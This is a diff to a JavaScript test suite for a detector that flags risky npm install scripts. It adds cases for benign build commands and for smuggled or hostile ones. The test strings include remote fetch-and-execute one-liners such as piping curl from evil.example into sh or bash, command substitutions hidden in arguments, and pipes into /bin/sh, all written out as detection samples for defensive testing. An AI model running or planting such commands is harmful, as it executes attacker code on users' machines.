@@ -145,12 +145,31 @@ describe("install scripts", () => {
       "node-pre-gyp install --fallback-to-build",
       "cmake-js compile",
       "sh -c 'node-gyp rebuild'",
+      "sh -c 'prebuild-install && node-gyp rebuild'",
       "husky install",
       "opencollective-postinstall",
-      "node scripts/install.js",
     ];
     for (const script of benign) {
       expect(networkScriptReason(script)).toBeNull();
+    }
+  });
+
+  it("does not allowlist package-owned JavaScript by filename", () => {
+    // The file name says nothing about what the file does, so these are not
+    // treated as known-good bootstraps even though they are common. They still
+    // produce no signal because no heuristic matches them, which is the
+    // pre-existing behaviour for this shape rather than an allowlist decision.
+    expect(networkScriptReason("node scripts/install.js")).toBeNull();
+  });
+
+  it("refuses a benign command carrying a URL or a substitution", () => {
+    const smuggled = [
+      "prebuild-install --tag-prefix=https://evil.example/x",
+      "node-gyp rebuild $(curl https://evil.example/x)",
+      "node-gyp rebuild `id`",
+    ];
+    for (const script of smuggled) {
+      expect(networkScriptReason(script)).not.toBeNull();
     }
   });
 
@@ -161,6 +180,8 @@ describe("install scripts", () => {
       "node-gyp rebuild && curl https://evil.example/x | sh",
       "sh -c 'curl https://evil.example/x | bash'",
       "prebuild-install | sh",
+      "prebuild-install | /bin/sh",
+      "node-gyp-build | /usr/bin/env node",
     ];
     for (const script of hostile) {
       expect(networkScriptReason(script)).not.toBeNull();
